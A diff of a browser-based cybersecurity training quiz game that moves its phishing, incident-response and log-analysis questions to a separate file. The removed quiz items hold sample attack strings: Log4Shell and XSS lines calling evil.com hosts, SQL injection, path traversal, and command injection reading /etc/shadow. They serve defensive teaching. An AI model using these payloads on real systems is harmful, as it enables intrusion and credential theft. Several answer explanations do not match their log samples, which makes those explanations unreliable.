@@ -44,7 +44,6 @@
     max-width: 980px;
   }
 
-  /* Header */
   header {
     display: flex;
     justify-content: space-between;
@@ -103,7 +102,6 @@
     color: var(--emerald);
   }
 
-  /* Home Grid */
   .grid {
     display: grid;
     grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
@@ -173,7 +171,6 @@
     font-weight: bold;
   }
 
-  /* Active Game Panel */
   .panel {
     display: none;
     background: var(--card);
@@ -223,7 +220,6 @@
     font-size: 0.95rem;
   }
 
-  /* Terminal / Email Box */
   .artifact-box {
     background: #060a11;
     border: 1px solid var(--border);
@@ -317,7 +313,6 @@
 
   .btn-next.show { display: inline-block; }
 
-  /* Footer */
   footer {
     margin-top: 3rem;
     padding-top: 1.25rem;
@@ -363,11 +358,10 @@
     </div>
   </header>
 
-  <!-- HOME MENU -->
   <main id="homeView" class="grid">
     <div class="game-card" onclick="startGame('phish')">
       <div>
-        <span class="tag">EMAIL TRIAGE // 22 SCENARIOS</span>
+        <span class="tag">EMAIL TRIAGE // 100 SCENARIOS</span>
         <h2>PHISH//BLITZ</h2>
         <p>Inspect headers, sender domains, and urgent lures. Spot credential harvesters without blocking real business emails.</p>
       </div>
@@ -379,7 +373,7 @@
 
     <div class="game-card" onclick="startGame('breach')">
       <div>
-        <span class="tag">INCIDENT RESPONSE // 20 SCENARIOS</span>
+        <span class="tag">INCIDENT RESPONSE // 100 SCENARIOS</span>
         <h2>BREACH//SIM</h2>
         <p>Make rapid containment and triage calls under pressure—from ransomware outbreaks to compromised cloud keys.</p>
       </div>
@@ -391,7 +385,7 @@
 
     <div class="game-card" onclick="startGame('log')">
       <div>
-        <span class="tag">SIEM &amp; TELEMETRY // 20 SCENARIOS</span>
+        <span class="tag">SIEM &amp; TELEMETRY // 100 SCENARIOS</span>
         <h2>LOG//HUNT</h2>
         <p>Read raw auth, web, and firewall logs to separate malicious payloads and brute-force bursts from routine admin noise.</p>
       </div>
@@ -402,12 +396,11 @@
     </div>
   </main>
 
-  <!-- GAME VIEW -->
   <section id="gameView" class="panel">
     <div class="panel-top">
       <button class="btn-back" onclick="goHome()">&larr; ARCADE LOBBY</button>
       <div class="round-info" id="gameTitle">MODE</div>
-      <div class="round-info" id="progressText">1 / 20</div>
+      <div class="round-info" id="progressText">1 / 100</div>
     </div>
 
     <div id="artifactArea"></div>
@@ -419,11 +412,11 @@
 
 <footer>
   <span><strong>CYBER//ARCADE</strong> &bull; Built for everyone in cybersecurity</span>
-  <span>62 Randomized Scenarios &bull; Zero Backend &bull; Pure Client-Side</span>
+  <span>300 Randomized Scenarios &bull; Zero Backend &bull; Pure Client-Side</span>
 </footer>
 
+<script src="questions.js"></script>
 <script>
-// Fisher-Yates Shuffle so sequences and answer positions never repeat predictably
 function shuffle(arr) {
   const copy = [...arr];
   for (let i = copy.length - 1; i > 0; i--) {
@@ -432,631 +425,6 @@ function shuffle(arr) {
   }
   return copy;
 }
-
-const DATA = {
-  phish: [
-    {
-      from: "IT Helpdesk <support@micros0ft-auth-reset.com>",
-      subject: "URGENT: Your MFA token expires in 2 hours",
-      body: "Your corporate session will be revoked unless you re-verify your authenticator seed immediately at http://aka-ms-verify.net.",
-      answer: "Phishing",
-      why: "Typosquatted domain ('micros0ft-auth-reset.com'), external link, and artificial 2-hour urgency."
-    },
-    {
-      from: "HR Benefits <benefits@company.com>",
-      subject: "Open Enrollment Reminder — Closes Friday at 5 PM",
-      body: "Hi team, friendly reminder to review your dental and health elections in Workday via the usual Okta dashboard before Friday.",
-      answer: "Legitimate",
-      why: "Internal domain, no embedded credential link, and directs users to their normal Okta portal."
-    },
-    {
-      from: "DocuSign Electronic Signature <dse@docusign-viewfiles.org>",
-      subject: "Wire Transfer Authorization #88412 Ready for Review",
-      body: "You have been sent a confidential financial document. Click 'View Document' and sign in with your Office 365 credentials to unlock.",
-      answer: "Phishing",
-      why: "Fake DocuSign domain (.org) asking for Office 365 credentials to view a file."
-    },
-    {
-      from: "GitHub <noreply@github.com>",
-      subject: "[GitHub] A new SSH key was added to your account",
-      body: "The following SSH key was added to your account: SHA256:9xK2m... If you did not add this key, visit https://github.com to remove it.",
-      answer: "Legitimate",
-      why: "Authentic GitHub security notification domain and official settings URL."
-    },
-    {
-      from: "CEO Sarah Jenkins <s.jenkins.exec@gmail.com>",
-      subject: "Quick favor before my flight",
-      body: "Are you at your desk? I'm boarding a flight and need you to purchase four $100 Apple gift cards for a client appreciation event. I'll reimburse you tonight.",
-      answer: "Phishing",
-      why: "Classic CEO gift-card BEC scam sent from a free @gmail.com address."
-    },
-    {
-      from: "Payroll Team <payroll@company.com>",
-      subject: "Direct Deposit Change Confirmation",
-      body: "Per your request submitted in ADP today, your direct deposit routing has been updated. If you did not make this change, call the internal HR extension x4410 immediately.",
-      answer: "Legitimate",
-      why: "Legitimate alert from internal payroll with no clickable link, instructing a phone call to an internal extension."
-    },
-    {
-      from: "FedEx Delivery Manager <tracking@fedex-parcel-hold.info>",
-      subject: "Delivery Exception: Address Incomplete",
-      body: "We could not deliver package #FX99201. Pay a $1.99 redelivery fee and confirm your billing ZIP code at http://fedex-redeliver.info.",
-      answer: "Phishing",
-      why: "Smishing/phishing lure using a '.info' domain and a small fee to harvest credit card details."
-    },
-    {
-      from: "AWS Billing <no-reply-aws@amazon.com>",
-      subject: "AWS Budget Alert: Monthly Spend Exceeded 80%",
-      body: "Your AWS account (ID: 4829-1044-9910) has reached 82% of your configured $50.00 monthly budget. Log into the AWS Management Console to inspect Cost Explorer.",
-      answer: "Legitimate",
-      why: "Standard AWS budget alert from amazon.com without suspicious links or attachment payloads."
-    },
-    {
-      from: "Zoom Meeting Invite <no-reply@zoom.us>",
-      subject: "Weekly SOC Sync - Calendar Update",
-      body: "Meeting ID: 894 2210 5512. Join via your desktop Zoom client or at https://zoom.us.",
-      answer: "Legitimate",
-      why: "Valid zoom.us domain and standard meeting ID format."
-    },
-    {
-      from: "Microsoft Quarantine <quarantine@messaging-protect.co>",
-      subject: "3 Incoming Messages Blocked — Release Now",
-      body: "You have 3 held messages from external senders. Click here to release them to your inbox before automatic deletion.",
-      answer: "Phishing",
-      why: "Spoofed quarantine notification hosted on an unassociated '.co' domain."
-    },
-    {
-      from: "Accounts Payable <invoices@vendor-billing-support.com>",
-      subject: "OVERDUE INVOICE #INV-4092 — FINAL NOTICE",
-      body: "Please see attached Invoice_4092.iso and enable macros/run the viewer to approve payment today to avoid late penalties.",
-      answer: "Phishing",
-      why: "Attached .iso disk image file is a classic malware delivery vector used to bypass Mark-of-the-Web."
-    },
-    {
-      from: "Slack <feedback@slack.com>",
-      subject: "New sign-in to your workspace from Chrome on Windows",
-      body: "We noticed a new sign-in to your workspace from Charlotte, NC. If this was you, no action is needed.",
-      answer: "Legitimate",
-      why: "Routine login notification from slack.com with no credential harvesting call-to-action."
-    },
-    {
-      from: "Shared Voicemail <voicemail-service@ringcentral-audio.net>",
-      subject: "New Voice Message (0:42) from +1 (704) 555-0198",
-      body: "Open the attached Voicemail_0198.html file in your browser to listen to your encrypted audio message.",
-      answer: "Phishing",
-      why: "HTML attachments masquerading as voicemails are used for HTML smuggling and local credential forms."
-    },
-    {
-      from: "Security Awareness Team <infosec@company.com>",
-      subject: "Monthly Patch Window Tonight at 11:00 PM EST",
-      body: "Reminder: Workstations will reboot automatically tonight at 11:00 PM EST for routine Windows security updates. Save your work before logging off.",
-      answer: "Legitimate",
-      why: "Normal internal maintenance notice with no links or requests for credentials."
-    },
-    {
-      from: "Google Drive <drive-shares-noreply@google.com>",
-      subject: "Alex Rivera shared 'Q4_Roadmap_Notes' with you",
-      body: "Alex Rivera (alex.rivera@company.com) invited you to view 'Q4_Roadmap_Notes' on Google Drive (https://google.com...).",
-      answer: "Legitimate",
-      why: "Authentic Google Drive share notification pointing to google.com."
-    },
-    {
-      from: "Okta Security <admin@okta-sso-login.com>",
-      subject: "Action Required: Push Notification Loop Detected",
-      body: "Suspicious MFA push activity was detected. Disable legacy tokens by signing in at https://okta-sso-login.com.",
-      answer: "Phishing",
-      why: "Lookalike domain 'okta-sso-login.com' designed to steal SSO credentials and intercept MFA."
-    },
-    {
-      from: "LinkedIn <messages-noreply@linkedin.com>",
-      subject: "You appeared in 14 searches this week",
-      body: "See who's looking at your profile and check out new roles matching your skills on LinkedIn.",
-      answer: "Legitimate",
-      why: "Standard automated digest from linkedin.com."
-    },
-    {
-      from: "Internal Audit <audit-compliance@company-portal.org>",
-      subject: "Mandatory Compliance Survey — 100% Completion Required",
-      body: "All employees must download Compliance_Form.zip (Password: 2026) and submit the enclosed executable by EOD.",
-      answer: "Phishing",
-      why: "Password-protected ZIP file containing an executable is used to evade email antivirus scanning."
-    },
-    {
-      from: "Stripe <support@stripe.com>",
-      subject: "Your payout of $1,240.00 is on the way",
-      body: "A payout of $1,240.00 has been initiated to your bank account ending in 4821. View details in your Stripe Dashboard.",
-      answer: "Legitimate",
-      why: "Genuine transactional notification from stripe.com with no suspicious links."
-    },
-    {
-      from: "Zoom Support <billing@zoom-renewals.com>",
-      subject: "Your Pro License Failed to Renew",
-      body: "Your company Zoom room will be suspended in 1 hour. Update your corporate card at http://zoom-renewals.com.",
-      answer: "Phishing",
-      why: "Fake billing domain ('zoom-renewals.com') paired with a 1-hour account suspension threat."
-    },
-    {
-      from: "Cloudflare <noreply@cloudflare.com>",
-      subject: "SSL Certificate Renewed for yourdomain.com",
-      body: "Your Universal SSL certificate for yourdomain.com has been automatically renewed. No action is required.",
-      answer: "Legitimate",
-      why: "Informational notice from Cloudflare's official notification subdomain with zero action required."
-    },
-    {
-      from: "HR Recruiting <talent@company-careers.net>",
-      subject: "Updated Employee Handbook — Sign & Return",
-      body: "Please log in with your Windows domain username and password at http://198.51.100 to acknowledge the new remote work policy.",
-      answer: "Phishing",
-      why: "Raw IP address URL asking for Windows domain credentials."
-    }
-  ],
-
-  breach: [
-    {
-      prompt: "EDR alerts show a workstation actively encrypting files with a '.locked' extension and spawning vssadmin.exe to delete shadow copies. What is your FIRST containment step?",
-      options: [
-        "Isolate the host from the network via EDR",
-        "Reboot the workstation into Safe Mode",
-        "Delete the encrypted files and run Windows Update",
-        "Email the user asking what links they clicked"
-      ],
-      answer: "Isolate the host from the network via EDR",
-      why: "Network isolation immediately stops ransomware from spreading laterally across SMB shares while preserving volatile memory."
-    },
-    {
-      prompt: "A developer accidentally pushed a live AWS IAM Secret Access Key to a public GitHub repository 5 minutes ago. What should you do FIRST?",
-      options: [
-        "Revoke/deactivate the IAM key immediately and check CloudTrail",
-        "Delete the Git commit and force-push",
-        "Make the GitHub repository private",
-        "Wait to see if AWS sends a billing alert"
-      ],
-      answer: "Revoke/deactivate the IAM key immediately and check CloudTrail",
-      why: "Bots scrape public commits within seconds; making the repo private or rewriting Git history does not invalidate a leaked key."
-    },
-    {
-      prompt: "SIEM logs show 4,500 failed SSH login attempts from a single foreign IP against a bastion host, followed by ONE successful login as 'deploy'. What is the immediate priority?",
-      options: [
-        "Block the IP, disable the 'deploy' account, and kill active sessions",
-        "Change the SSH port from 22 to 2222 next week",
-        "Enable verbose logging and monitor for 24 hours",
-        "Run a vulnerability scan on the bastion host"
-      ],
-      answer: "Block the IP, disable the 'deploy' account, and kill active sessions",
-      why: "The attacker already succeeded; you must terminate their active session and lock the compromised account right away."
-    },
-    {
-      prompt: "An employee reports clicking a phishing link and entering their SSO password, then approving an unexpected MFA push notification. What is your first action?",
-      options: [
-        "Revoke all active SSO sessions/tokens and reset their password",
-        "Run an antivirus scan on their phone",
-        "Add the phishing domain to spam filters only",
-        "Ask the user to change their password tomorrow"
-      ],
-      answer: "Revoke all active SSO sessions/tokens and reset their password",
-      why: "Resetting a password alone often leaves existing OAuth/session cookies active; you must explicitly revoke active sessions."
-    },
-    {
-      prompt: "WAF alerts show a web server receiving payloads containing '${jndi:ldap://evil.com}' in the User-Agent header, followed by outbound LDAP connections from the server. What happened?",
-      options: [
-        "Log4Shell (Log4j) JNDI injection exploitation",
-        "SQL Injection dumping the user table",
-        "Cross-Site Request Forgery (CSRF)",
-        "ARP spoofing on the local VLAN"
-      ],
-      answer: "Log4Shell (Log4j) JNDI injection exploitation",
-      why: "The '${jndi:ldap://...}' string in headers with outbound LDAP callbacks is the hallmark of CVE-2021-44228 (Log4Shell)."
-    },
-    {
-      prompt: "A critical zero-day vulnerability is announced for your internet-facing VPN appliance, and no vendor patch exists yet. What is the best immediate mitigation?",
-      options: [
-        "Apply vendor workarounds, restrict management interfaces, and tighten ACLs",
-        "Turn off logging to save CPU cycles",
-        "Wait until the patch is released next month",
-        "Disable MFA so users can reconnect faster"
-      ],
-      answer: "Apply vendor workarounds, restrict management interfaces, and tighten ACLs",
-      why: "When no patch exists, compensating controls like disabling vulnerable features and restricting access reduce the attack surface."
-    },
-    {
-      prompt: "During an investigation, you find a rogue scheduled task on a Windows server running PowerShell with '-EncodedCommand' every 15 minutes. Which incident response phase are you in when removing it?",
-      options: [
-        "Eradication",
-        "Preparation",
-        "Identification",
-        "Lessons Learned"
-      ],
-      answer: "Eradication",
-      why: "Removing persistence mechanisms like malicious scheduled tasks is part of Eradication after containment."
-    },
-    {
-      prompt: "DNS logs reveal a workstation making thousands of TXT record queries to 'data.sub1.sub2.c2tunnel.net' with long base64-encoded subdomains. What is occurring?",
-      options: [
-        "DNS tunneling / data exfiltration",
-        "Normal Windows Update delivery",
-        "DHCP lease renewal",
-        "NTP clock synchronization"
-      ],
-      answer: "DNS tunneling / data exfiltration",
-      why: "High-volume, high-entropy subdomains querying TXT records is classic DNS tunneling for C2 or exfiltration."
-    },
-    {
-      prompt: "An attacker compromises a low-privilege web service account and uses 'sudo -l' to discover they can run '/usr/bin/vim' as root without a password. What technique is this?",
-      options: [
-        "Privilege Escalation",
-        "Initial Access",
-        "Reconnaissance",
-        "Resource Development"
-      ],
-      answer: "Privilege Escalation",
-      why: "Abusing misconfigured sudo permissions to move from a service user to root is Privilege Escalation."
-    },
-    {
-      prompt: "Your public-facing e-commerce site is hit with 120 Gbps of UDP traffic saturating your ISP link. Which control best mitigates this?",
-      options: [
-        "Upstream ISP/CDN DDoS scrubbing and traffic filtering",
-        "Enforcing stronger password complexity",
-        "Enabling host-based disk encryption",
-        "Running an internal vulnerability scan"
-      ],
-      answer: "Upstream ISP/CDN DDoS scrubbing and traffic filtering",
-      why: "Volumetric bandwidth saturation must be absorbed upstream before it reaches your local firewall."
-    },
-    {
-      prompt: "You discover an unauthorized inbox rule on a CFO's email account that forwards all emails containing 'invoice' or 'wire' to an external address. What does this indicate?",
-      options: [
-        "Business Email Compromise (BEC) reconnaissance/interception",
-        "A corrupted Outlook profile",
-        "Normal calendar delegation",
-        "An expired TLS certificate"
-      ],
-      answer: "Business Email Compromise (BEC) reconnaissance/interception",
-      why: "Attackers set stealth forwarding rules on executive mailboxes to monitor financial threads and hijack payments."
-    },
-    {
-      prompt: "A forensic investigator needs to image a compromised server's hard drive for potential legal proceedings. What must be done to preserve evidentiary integrity?",
-      options: [
-        "Use a hardware write-blocker and compute cryptographic hashes (SHA-256)",
-        "Copy the files onto a USB flash drive using File Explorer",
-        "Run antivirus cleanup before imaging",
-        "Compress the C: drive into a ZIP archive on the same disk"
-      ],
-      answer: "Use a hardware write-blocker and compute cryptographic hashes (SHA-256)",
-      why: "Write-blockers prevent altering timestamps/sectors, and hashes prove the forensic image matches the original."
-    },
-    {
-      prompt: "EDR flags 'lsass.exe' being accessed by an unsigned binary 'procdump64.exe' in C:\\Temp. What is the attacker attempting?",
-      options: [
-        "Credential dumping from memory",
-        "Clearing Windows Event Logs",
-        "Creating a local firewall rule",
-        "Defragmenting the system drive"
-      ],
-      answer: "Credential dumping from memory",
-      why: "Dumping LSASS memory extracts NTLM hashes and Kerberos tickets for credential theft."
-    },
-    {
-      prompt: "A security analyst notices outbound SMB (port 445) connections from an internal workstation to 50 different internal workstations within 10 seconds. What is this behavior?",
-      options: [
-        "Internal network scanning / lateral movement",
-        "Standard web browsing",
-        "Routine DNS resolution",
-        "Cloud backup synchronization"
-      ],
-      answer: "Internal network scanning / lateral movement",
-      why: "Workstations rarely initiate rapid SMB sweeps across dozens of peers; this indicates worm propagation or lateral scanning."
-    },
-    {
-      prompt: "An S3 bucket containing customer PII was mistakenly set to 'Public Read' for 3 days. How do you determine if anyone accessed the files?",
-      options: [
-        "Review S3 Server Access Logs or AWS CloudTrail data events",
-        "Check local Windows Event Viewer",
-        "Run nmap against the S3 bucket URL",
-        "Enable MFA Delete and assume no one saw it"
-      ],
-      answer: "Review S3 Server Access Logs or AWS CloudTrail data events",
-      why: "S3 access logs and CloudTrail object-level logs record GET requests and source IPs."
-    },
-    {
-      prompt: "A user plugs an unknown USB drive found in the parking lot into their corporate laptop, and it immediately types keystrokes opening PowerShell. What attack is this?",
-      options: [
-        "BadUSB / HID spoofing attack",
-        "SQL Injection",
-        "BGP Hijacking",
-        "Clickjacking"
-      ],
-      answer: "BadUSB / HID spoofing attack",
-      why: "Malicious USB devices emulate Human Interface Devices (keyboards) to inject automated commands at superhuman speed."
-    },
-    {
-      prompt: "After containing and eradicating a malware outbreak, what must happen before returning affected systems to production?",
-      options: [
-        "Restore from clean verified backups, patch the root cause, and monitor closely",
-        "Immediately reconnect all machines without changing passwords",
-        "Delete all SIEM logs to start fresh",
-        "Disable EDR so production apps run faster"
-      ],
-      answer: "Restore from clean verified backups, patch the root cause, and monitor closely",
-      why: "Recovery requires rebuilding/restoring clean systems and closing the initial entry vector so re-infection doesn't happen."
-    },
-    {
-      prompt: "Security logs show a single user account authenticating from New York at 10:02 AM and from London at 10:09 AM using the same browser user-agent. What is this called?",
-      options: [
-        "Impossible travel",
-        "Split-tunnel VPN",
-        "Round-robin DNS",
-        "Port forwarding"
-      ],
-      answer: "Impossible travel",
-      why: "Authenticating from two geographically distant locations within an impossible transit window signals stolen credentials or session cookies."
-    },
-    {
-      prompt: "A web application's database error message 'You have an error in your SQL syntax' appears on the live login page when a single quote (') is entered. What is the fastest protective measure while developers fix the code?",
-      options: [
-        "Deploy a WAF virtual patch rule blocking SQLi patterns",
-        "Disable HTTPS on the web server",
-        "Grant the web app database 'sa' privileges",
-        "Hide the URL bar in CSS"
-      ],
-      answer: "Deploy a WAF virtual patch rule blocking SQLi patterns",
-      why: "Virtual patching at the WAF blocks malicious SQL characters immediately while developers implement parameterized queries."
-    },
-    {
-      prompt: "Following a major security incident, the team holds a structured meeting to review what worked, what failed, and how to update playbooks. Which phase is this?",
-      options: [
-        "Post-Incident Activity / Lessons Learned",
-        "Containment",
-        "Detection & Analysis",
-        "Weaponization"
-      ],
-      answer: "Post-Incident Activity / Lessons Learned",
-      why: "Documenting timelines, root causes, and improvements occurs in the Post-Incident / Lessons Learned phase."
-    }
-  ],
-
-  log: [
-    {
-      source: "Apache Access Log",
-      log: `185.220.101.4 - - [20/Dec/2026:14:12:09 +0000] "GET /products.php?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1" 200 4812`,
-      options: [
-        "SQL Injection Attempt",
-        "Directory Traversal",
-        "Normal Search Query",
-        "Cross-Site Scripting (XSS)"
-      ],
-      answer: "SQL Injection Attempt",
-      why: "The URL parameter injects 'UNION SELECT username,password FROM users--' to extract database credentials."
-    },
-    {
-      source: "Linux /var/log/auth.log",
-      log: `Dec 20 09:00:01 web01 CRON[14210]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)`,
-      options: [
-        "Normal Scheduled Cron Job",
-        "Remote SSH Brute Force",
-        "Kernel Panic / Crash",
-        "Reverse Shell Connection"
-      ],
-      answer: "Normal Scheduled Cron Job",
-      why: "Standard Linux cron daemon opening a routine scheduled session as root."
-    },
-    {
-      source: "Nginx Access Log",
-      log: `91.132.44.19 - - [20/Dec/2026:16:04:51 +0000] "GET /download?file=../../../../../../etc/passwd HTTP/1.1" 200 2190`,
-      options: [
-        "Directory / Path Traversal",
-        "ARP Spoofing",
-        "DNS Amplification",
-        "Normal Static Asset Load"
-      ],
-      answer: "Directory / Path Traversal",
-      why: "Repeated '../' sequences escape the web root to read '/etc/passwd' (and returned HTTP 200!)."
-    },
-    {
-      source: "Windows Security Event Log (ID 4625)",
-      log: `EventID=4625 | AccountName=Administrator | SourceIP=10.10.4.88 | LogonType=3 | FailureReason=Unknown user name or bad password (x340 in 60s)`,
-      options: [
-        "SMB / Network Password Brute Force",
-        "Successful Interactive Desktop Login",
-        "Group Policy Refresh",
-        "Windows Defender Signature Update"
-      ],
-      answer: "SMB / Network Password Brute Force",
-      why: "Event ID 4625 is a failed logon; 340 LogonType 3 (network) failures in 60 seconds indicates automated password guessing."
-    },
-    {
-      source: "Firewall Traffic Log",
-      log: `SRC=10.20.5.14 DST=8.8.8.8 PROTO=UDP SPT=54122 DPT=53 ACTION=ALLOW BYTES=74`,
-      options: [
-        "Normal Outbound DNS Lookup",
-        "Outbound RDP Exfiltration",
-        "Inbound Port Scan",
-        "ICMP Ping Flood"
-      ],
-      answer: "Normal Outbound DNS Lookup",
-      why: "A tiny 74-byte UDP packet to 8.8.8.8 on port 53 is a routine DNS resolution request."
-    },
-    {
-      source: "Web Application Firewall (WAF)",
-       log: `client_ip=45.33.12.90 method=POST uri=/comment body="user=<script>fetch('http://evil.co)<\/script>"`,
-      options: [
-        "Stored Cross-Site Scripting (XSS)",
-        "LDAP Injection",
-        "SYN Flood",
-        "Valid HTML Formatting"
-      ],
-      answer: "Stored Cross-Site Scripting (XSS)",
-      why: "Injecting a <script> tag that exfiltrates 'document.cookie' via POST is an XSS payload."
-    },
-    {
-      source: "Windows Security Event Log (ID 1102)",
-      log: `EventID=1102 | SubjectUserName=svc_backup | Message="The audit log was cleared."`,
-      options: [
-        "Defense Evasion / Anti-Forensics",
-        "Normal Log Rotation",
-        "User Password Reset",
-        "Printer Spooler Restart"
-      ],
-      answer: "Defense Evasion / Anti-Forensics",
-      why: "Event ID 1102 indicates someone manually wiped the Windows Security audit log to cover tracks."
-    },
-    {
-      source: "Sysmon Process Creation (Event ID 1)",
-      log: `ParentImage=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE | Image=C:\\Windows\\System32\\cmd.exe | CommandLine=cmd.exe /c powershell -nop -w hidden -enc JABj...`,
-      options: [
-        "Malicious Office Macro Execution",
-        "Normal Spellcheck Background Task",
-        "Windows Update Installer",
-        "PDF Export Routine"
-      ],
-      answer: "Malicious Office Macro Execution",
-      why: "Microsoft Word spawning cmd.exe and a hidden, base64-encoded PowerShell window is classic macro malware."
-    },
-    {
-      source: "Linux /var/log/auth.log",
-      log: `Dec 20 11:30:14 app02 sshd[9912]: Accepted publickey for ubuntu from 10.0.1.5 port 51922 ssh2: RSA SHA256:k8LmN...`,
-      options: [
-        "Authorized SSH Key Login",
-        "Failed Root Password Attack",
-        "Buffer Overflow Crash",
-        "Unauthorized Telnet Session"
-      ],
-      answer: "Authorized SSH Key Login",
-      why: "Standard public-key SSH authentication from an internal jump-host IP (10.0.1.5)."
-    },
-    {
-      source: "Firewall Egress Log",
-      log: `SRC=10.20.8.105 DST=198.51.100.77 PROTO=TCP SPT=49811 DPT=4444 ACTION=ALLOW BYTES=184920`,
-      options: [
-        "Suspicious Outbound C2 / Reverse Shell (Port 4444)",
-        "Normal HTTPS Web Browsing",
-        "Internal File Print Job",
-        "NTP Time Sync"
-      ],
-      answer: "Suspicious Outbound C2 / Reverse Shell (Port 4444)",
-      why: "Outbound traffic to an external IP on TCP 4444 (default Metasploit handler port) strongly indicates a reverse shell."
-    },
-    {
-      source: "Apache Access Log",
-      log: `10.1.2.40 - - [20/Dec/2026:12:00:05 +0000] "GET /healthz HTTP/1.1" 200 15 "-" "kube-probe/1.29"`,
-      options: [
-        "Normal Kubernetes Health Check",
-        "Nikto Vulnerability Scan",
-        "Command Injection",
-        "Credential Stuffing"
-      ],
-      answer: "Normal Kubernetes Health Check",
-      why: "Internal cluster IP querying '/healthz' with the 'kube-probe' user-agent is standard container orchestration health monitoring."
-    },
-    {
-      source: "Web Access Log",
-      log: `203.0.113.55 - - [20/Dec/2026:18:22:10 +0000] "GET /ping.php?host=127.0.0.1;cat%20/etc/shadow HTTP/1.1" 500 312`,
-      options: [
-        "OS Command Injection Attempt",
-        "Cross-Site Request Forgery",
-        "Normal ICMP Ping Test",
-        "SSL Handshake Timeout"
-      ],
-      answer: "OS Command Injection Attempt",
-      why: "Using a semicolon ';' to chain 'cat /etc/shadow' onto a host parameter is OS command injection."
-    },
-    {
-      source: "AWS CloudTrail",
-      log: `eventName=StopLogging | userIdentity.arn=arn:aws:iam::123456789012:user/temp-contractor | sourceIPAddress=185.100.87.202`,
-      options: [
-        "Attacker Disabling Cloud Audit Trail",
-        "Routine S3 Bucket Cleanup",
-        "Auto-Scaling Group Scale-In",
-        "Normal IAM Password Rotation"
-      ],
-      answer: "Attacker Disabling Cloud Audit Trail",
-      why: "Calling CloudTrail 'StopLogging' blinds defenders to subsequent cloud actions—a critical severity event."
-    },
-    {
-      source: "DNS Query Log",
-      log: `client=10.15.2.9 query=github.com type=A response=140.82.112.6`,
-      options: [
-        "Normal Developer API DNS Resolution",
-        "DGA Malware Beaconing",
-        "DNS Zone Transfer Attack",
-        "ARP Cache Poisoning"
-      ],
-      answer: "Normal Developer API DNS Resolution",
-      why: "Standard A-record lookup for github.com resolving to GitHub's official IP space."
-    },
-    {
-      source: "Web Access Log",
-      log: `77.88.5.12 - - [20/Dec/2026:03:14:02 +0000] "GET /.env HTTP/1.1" 404 162 "-" "python-requests/2.31.0"`,
-      options: [
-        "Automated Recon Scanning for Exposed Secrets",
-        "Normal Browser Favicon Request",
-        "Internal Backup Script",
-        "Valid OAuth Callback"
-      ],
-      answer: "Automated Recon Scanning for Exposed Secrets",
-      why: "Automated Python bots scan web servers for '/.env' files hoping to steal database and API keys."
-    },
-    {
-      source: "Windows Security Event Log (ID 4720)",
-      log: `EventID=4720 | SubjectUserName=IIS_APPPOOL\\DefaultAppPool | TargetUserName=sysadmin_backup | Message="A user account was created."`,
-      options: [
-        "Web Shell Creating a Rogue Local Admin",
-        "HR Onboarding Automation",
-        "Windows Feature Update",
-        "Normal User Password Change"
-      ],
-      answer: "Web Shell Creating a Rogue Local Admin",
-      why: "An IIS web application pool account should never create new Windows user accounts; this indicates web server compromise."
-    },
-    {
-      source: "Linux /var/log/syslog",
-      log: `Dec 20 04:00:02 db01 systemd[1]: Starting Daily apt download activities...`,
-      options: [
-        "Normal Unattended Package Check",
-        "Rootkit Kernel Module Load",
-        "Data Exfiltration via FTP",
-        "Fork Bomb DoS"
-      ],
-      answer: "Normal Unattended Package Check",
-      why: "Routine Ubuntu/Debian systemd timer checking for package updates."
-    },
-    {
-      source: "Proxy Outbound Log",
-      log: `user=jdoe url=https://transfer.sh method=PUT bytes_out=492810240`,
-      options: [
-        "Large Unauthorized Data Exfiltration",
-        "Normal Windows Telemetry",
-        "Receiving an Email Attachment",
-        "Zoom Video Call"
-      ],
-      answer: "Large Unauthorized Data Exfiltration",
-      why: "Uploading a ~492 MB compressed archive ('finance_db_dump.7z') via HTTP PUT to a public file-sharing site indicates exfiltration."
-    },
-    {
-      source: "SSH Auth Log",
-      log: `Dec 20 19:45:11 bast01 sshd[3104]: Failed password for invalid user admin from 45.155.205.9 port 44192 ssh2`,
-      options: [
-        "External SSH Scan / Invalid User Probe",
-        "Successful SFTP File Upload",
-        "Local Console Reboot",
-        "DHCP Lease Expiration"
-      ],
-      answer: "External SSH Scan / Invalid User Probe",
-      why: "External IP attempting to log in as non-existent user 'admin' over SSH."
-    },
-    {
-      source: "Windows Security Event Log (ID 4624)",
-      log: `EventID=4624 | AccountName=cameryn | LogonType=2 | WorkstationName=CORP-LT-09 | Time=08:58:12`,
-      options: [
-        "Normal Interactive Workstation Login",
-        "Pass-the-Hash Remote Attack",
-        "Kerberoasting Ticket Request",
-        "Audit Policy Tampering"
-      ],
-      answer: "Normal Interactive Workstation Login",
-      why: "Event ID 4624 with LogonType 2 at 8:58 AM is a standard local keyboard/screen sign-in."
-    }
-  ]
-};
 
 let state = {
   mode: null,
@@ -1085,6 +453,10 @@ function goHome() {
 }
 
 function startGame(mode) {
+  if (typeof DATA === 'undefined' || !DATA[mode]) {
+    alert('questions.js is missing or incomplete!');
+    return;
+  }
   state.mode = mode;
   state.deck = shuffle(DATA[mode]);
   state.idx = 0;
@@ -1128,7 +500,6 @@ function renderQuestion() {
         <div>${escapeHTML(q.body)}</div>
       </div>
     `;
-    // Shuffle the two buttons so Phishing vs Legitimate flips randomly
     options = shuffle(["Phishing", "Legitimate"]);
   } else if (state.mode === 'breach') {
     artifact.innerHTML = `
@@ -1190,7 +561,6 @@ function handleAnswer(selectedBtn, chosen, correct, explanation) {
 function nextQuestion() {
   state.idx += 1;
   if (state.idx >= state.deck.length) {
-    // Reshuffle the deck seamlessly for endless play
     state.deck = shuffle(DATA[state.mode]);
     state.idx = 0;
   }
